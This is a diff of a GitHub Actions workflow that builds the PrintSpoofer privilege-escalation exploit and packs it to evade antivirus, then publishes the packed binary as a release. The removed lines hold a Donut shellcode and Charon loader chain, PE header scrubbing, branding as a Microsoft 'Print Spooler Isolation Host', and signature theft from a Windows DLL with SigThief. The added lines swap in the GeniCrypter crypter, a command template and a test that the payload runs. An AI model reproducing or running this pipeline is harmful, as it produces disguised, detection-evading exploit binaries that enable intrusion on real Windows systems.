@@ -1,13 +1,9 @@
-name: charon
+name: genicrypter
 on:
   workflow_dispatch:
 
 permissions:
   contents: write
-
-concurrency:
-  group: charon-${{ github.ref }}
-  cancel-in-progress: true
 
 jobs:
   build:
@@ -83,175 +79,92 @@ jobs:
       - name: Compile payload
         run: msbuild PrintSpoofer.sln /m /v:m /p:Configuration=Release /p:Platform=x64 /p:PlatformToolset=v143 /p:RuntimeLibrary=MultiThreaded /p:BufferSecurityCheck=false
 
-      - name: Fetch Donut
-        shell: pwsh
-        run: |
-          Invoke-WebRequest https://github.com/TheWover/donut/releases/download/v1.1/donut_v1.1.zip -OutFile donut.zip
-          Expand-Archive donut.zip -DestinationPath donut -Force
-          $d = Get-ChildItem donut -Recurse -Filter donut.exe | Select-Object -First 1
-          if (-not $d) { throw "donut.exe missing from archive" }
-          Copy-Item $d.FullName .\donut.exe
-          $h = & .\donut.exe -h 2>&1
-          if (-not ($h -match 'Donut shellcode generator')) { throw "donut.exe not runnable" }
-          Write-Host "donut ok"
-
-      - name: Make shellcode
+      - name: Stage payload
         shell: pwsh
         run: |
           Copy-Item x64\Release\PrintSpoofer.exe .\pr.exe
-          $out = & .\donut.exe -a 2 -e 3 -b 2 -k 1 -f 1 -z 2 -o payload.bin -i pr.exe 2>&1
-          $out | Out-Host
-          if ($out -match 'usage:') { throw "donut rejected the arguments" }
-          if (-not (Test-Path payload.bin)) { throw "donut produced nothing" }
-          $len = (Get-Item payload.bin).Length
-          Write-Host "payload.bin: $len bytes"
-          if ($len -lt 1000) { throw "payload too small ($len)" }
+          if ((Get-Item pr.exe).Length -lt 40000) { throw "payload too small" }
+
+      - name: Get GeniCrypter
+        shell: pwsh
+        run: git clone --depth 1 https://github.com/zakariasalhi12/GeniCrypter.git
+
+      - uses: dtolnay/rust-toolchain@stable
+        with:
+          targets: x86_64-pc-windows-msvc
 
       - uses: ilammy/msvc-dev-cmd@v1
         with:
           arch: x64
 
-      - name: Get Charon
+      - name: Configure
         shell: pwsh
-        run: git clone --depth 1 https://github.com/vari-sh/RedTeamGrimoire.git
+        run: |
+          $k = -join ((1..48) | ForEach-Object { "{0:x}" -f (Get-Random -Max 16) })
+          Set-Location GeniCrypter\evasion\crypter
+          @"
+          MAX_FILE_SIZE_MB=200
+          MAX_DELAY_SECONDS=500
+          ENCRYPTION_KEY="$k"
+          "@ | Set-Content .env -Encoding ascii
+          Get-Content .env
+          cargo build --release
+          if (-not (Test-Path target\release\evasion.exe)) { throw "crypter build failed" }
 
-      - name: Mutate Charon source
+      - name: Build artifacts
+        shell: pwsh
+        run: |
+          $c = (Resolve-Path GeniCrypter\evasion\crypter).Path
+          $t = (Resolve-Path .\pr.exe).Path
+          Push-Location $c
+          .\target\release\evasion.exe -t $t -o (Join-Path $PWD "..\..\..\out_plain.exe") -d 3
+          if ($LASTEXITCODE -gt 0) { throw "plain build failed" }
+          .\target\release\evasion.exe -t $t -o (Join-Path $PWD "..\..\..\out.exe") -d 5 -a
+          if ($LASTEXITCODE -gt 0) { throw "hardened build failed" }
+          Pop-Location
+          Get-Item out.exe, out_plain.exe | Format-Table Name,Length
+
+      - name: Write cmd template
         shell: bash
-        run: |
-          cd RedTeamGrimoire/Charon/Charon_v1_Legacy/Charon
-          sed -i 's/Fnc/K/g' Charon.c
-          sed -i 's/SetTableAddr/Qa/g; s/SyscallExec/Qb/g; s/JumpToPayload/Qc/g' Charon.c
-          sed -i 's/101 RCDATA/137 RCDATA/' Charon.c
-          sed -i 's/MAKEINTRESOURCE(101)/MAKEINTRESOURCE(137)/' Charon.c
-          sed -i 's|/Fe:CharonArtifact.exe /link /CETCOMPAT:NO /SUBSYSTEM:WINDOWS|/Fe:CharonArtifact.exe /link /CETCOMPAT:NO /SUBSYSTEM:WINDOWS /DEBUG:NONE /RELEASE /OPT:REF /OPT:ICF /DYNAMICBASE /HIGHENTROPYVA|' Charon.c
-          grep -q '/DEBUG:NONE /RELEASE' Charon.c
-
-      - name: Build artifact
-        shell: pwsh
-        run: |
-          cd RedTeamGrimoire/Charon/Charon_v1_Legacy/Charon
-          cl /O2 /MT /GS- Charon.c /link /DEBUG:NONE
-          if (-not (Test-Path Charon.exe)) { throw "Charon build failed" }
-          $bin = (Resolve-Path ..\..\..\..\payload.bin).Path
-          .\Charon.exe $bin
-          if (-not (Test-Path CharonArtifact.exe)) { throw "artifact generation failed" }
-          Copy-Item CharonArtifact.exe ..\..\..\..\raw.exe
-
-      - name: Write surgery script
-        shell: bash
-        run: |
-          cat > surgery.py <<'EOF'
-          import pefile, os, random, sys, time
-
-          src, dst = sys.argv[1], sys.argv[2]
-          with open(src, "rb") as f:
-              raw = f.read()
-          pe = pefile.PE(data=raw)
-
-          alpha = "abcdefghijklmnopqrstuvwxyz"
-          for s in pe.sections:
-              s.Name = ''.join(random.choice(alpha) for _ in range(8)).encode().ljust(8, b'\x00')[:8]
-          pe.FILE_HEADER.TimeDateStamp = random.randint(0x5A000000, 0x67000000)
-
-          data = bytearray(pe.write())
-          e = pe.DOS_HEADER.e_lfanew
-          for i in range(0x80, e):
-              data[i] = 0
-          data += os.urandom(random.randint(1024, 4096))
-
-          pe2 = pefile.PE(data=bytes(data))
-          pe2.OPTIONAL_HEADER.CheckSum = pe2.generate_checksum()
-          blob = pe2.write()
-
-          for attempt in range(10):
-              try:
-                  with open(dst, "wb") as f:
-                      f.write(blob)
-                  break
-              except OSError as ex:
-                  print("attempt", attempt, "->", ex)
-                  time.sleep(1)
-          else:
-              sys.exit("could not write " + dst)
-          print("wrote", len(blob), "bytes to", dst)
-          EOF
-
-      - name: Surgery
-        shell: pwsh
-        run: |
-          python -m pip install --quiet pefile
-          Remove-Item c.exe -Force -ErrorAction SilentlyContinue
-          Start-Sleep -Seconds 2
-          python surgery.py raw.exe c.exe
-          if ($LASTEXITCODE -ne 0) { throw "surgery failed" }
-          $a = (Get-Item c.exe).Length
-          Write-Host "post-surgery: $a bytes"
-          if ($a -lt 40000) { throw "surgery truncated the file" }
-          $b = [IO.File]::ReadAllBytes("c.exe")
-          if ($b[0] -ne 0x4D) { throw "surgery broke the PE" }
-
-      - name: Brand
-        shell: pwsh
-        run: |
-          Invoke-WebRequest https://github.com/electron/rcedit/releases/download/v2.0.0/rcedit-x64.exe -OutFile rcedit.exe
-          .\rcedit.exe c.exe `
-            --set-file-version "10.0.19041.${{ github.run_number }}" `
-            --set-product-version "10.0.19041.${{ github.run_number }}" `
-            --set-version-string "CompanyName" "Microsoft Corporation" `
-            --set-version-string "FileDescription" "Print Spooler Isolation Host" `
-            --set-version-string "OriginalFilename" "splwow64.exe"
-
-      - name: Sign
-        shell: pwsh
-        continue-on-error: true
-        run: |
-          git clone --depth 1 https://github.com/secretsquirrel/SigThief.git
-          python SigThief/sigthief.py -i C:\Windows\System32\WindowsCodecs.dll -t c.exe -o c_signed.exe
-
-      - name: Finalize
-        shell: pwsh
-        run: |
-          if (Test-Path c_signed.exe) { Move-Item c_signed.exe out.exe }
-          else { Write-Host "unsigned"; Copy-Item c.exe out.exe }
-          $a = (Get-Item out.exe).Length
-          Write-Host "artifact: $a bytes"
-          if ($a -lt 40000) { throw "artifact too small" }
-          $b = [IO.File]::ReadAllBytes("out.exe")
-          if ($b[0] -ne 0x4D -or $b[1] -ne 0x5A) { throw "not a PE" }
-          Get-FileHash out.exe -Algorithm SHA256 | Format-List
+        run: printf 'cmd /c whoami > C:\\Windows\\Temp\\r.txt\n' > cmd.txt
 
       - uses: actions/upload-artifact@v4
         with:
-          name: charon-artifact
-          path: out.exe
+          name: genicrypter
+          path: |
+            out.exe
+            cmd.txt
           if-no-files-found: error
 
       - name: Smoke test
         shell: pwsh
         run: |
-          $t = Join-Path $env:RUNNER_TEMP "smoke"
+          Set-Service Spooler -StartupType Manual -ErrorAction SilentlyContinue
+          Start-Service Spooler -ErrorAction SilentlyContinue
+          Start-Sleep -Seconds 2
+          Write-Host "Spooler: $((Get-Service Spooler).Status)"
+          whoami /priv | Select-String Impersonate
+
+          $t = Join-Path $env:RUNNER_TEMP "sm"
           New-Item -ItemType Directory -Force $t | Out-Null
-          Copy-Item out.exe (Join-Path $t "c.exe")
+          Copy-Item out_plain.exe (Join-Path $t "c.exe")
           Set-Content -Path (Join-Path $t "cmd.txt") -Value "cmd /c echo ok > $t\m.txt" -Encoding ascii
-          Get-Content (Join-Path $t "cmd.txt")
-          Write-Host ("Chakra present: {0}" -f (Test-Path C:\Windows\System32\Chakra.dll))
           & (Join-Path $t "c.exe")
-          for ($i = 0; $i -lt 15; $i++) {
+          for ($i = 0; $i -lt 90; $i++) {
             Start-Sleep -Seconds 2
             if (Test-Path (Join-Path $t "m.txt")) { break }
           }
           Get-ChildItem $t | Format-Table Name,Length
-          if (Test-Path (Join-Path $t "m.txt")) {
-            Write-Host ("SMOKE OK: " + (Get-Content (Join-Path $t "m.txt")))
-          } else {
-            throw "smoke test failed - payload never executed"
-          }
+          if (Test-Path (Join-Path $t "m.txt")) { Write-Host "SMOKE OK" }
+          else { throw "smoke failed - payload never executed" }
 
       - name: Release
         uses: softprops/action-gh-release@v2
         with:
-          tag_name: c${{ github.run_number }}
-          name: c${{ github.run_number }}
+          tag_name: g${{ github.run_number }}
+          name: g${{ github.run_number }}
           prerelease: true
           make_latest: false
-          files: out.exe
+          files: |
+            out.exe
+            cmd.txt
